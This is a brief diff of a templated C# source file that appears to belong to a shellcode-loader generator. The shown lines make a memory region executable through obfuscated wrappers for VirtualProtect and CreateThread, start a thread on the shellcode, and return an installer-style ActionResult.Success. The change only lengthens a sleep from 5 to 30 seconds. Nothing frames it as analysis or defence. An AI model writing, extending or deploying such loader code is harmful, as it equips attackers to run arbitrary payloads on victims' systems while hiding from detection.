@@ -82,7 +82,7 @@ namespace {{ namespace }}
             obf_VirtualProtect(addr, (uint)shellcode.Length, 0x20, ref oldProtect);
             uint threadId = 0;
             obf_CreateThread(0, 0, addr, IntPtr.Zero, 0, ref threadId);
-            obf_Sleep(5000);
+            obf_Sleep(30000);
             return ActionResult.Success;
         }
 {% else %}
